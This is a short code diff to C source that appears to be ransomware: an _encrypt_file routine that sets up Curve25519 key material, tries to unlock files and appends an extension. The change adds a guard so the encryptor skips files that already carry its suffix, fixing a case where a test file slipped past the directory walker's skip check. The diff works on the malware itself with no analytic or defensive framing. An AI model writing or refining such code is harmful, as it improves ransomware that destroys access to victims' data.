@@ -196,6 +196,9 @@ static BOOL _tag_eq(const BYTE* a, const BYTE* b, DWORD n) {
 
 DWORDLONG _encrypt_file(WCHAR* filePath) {
     const uint8_t basepoint[32] = { 9 };
+    { /* guard: never re-encrypt a file that already carries the suffix (testfile path bypassed the walker's skip) */
+      int fl = lstrlenW(filePath); const WCHAR* ex = _ext(); int el = lstrlenW(ex);
+      if (fl > el && _suffix_ci(filePath + fl - el, ex, el)) return 0; }
 
     BOOL tryToUnlock = TRUE;
     LARGE_INTEGER fileSize;
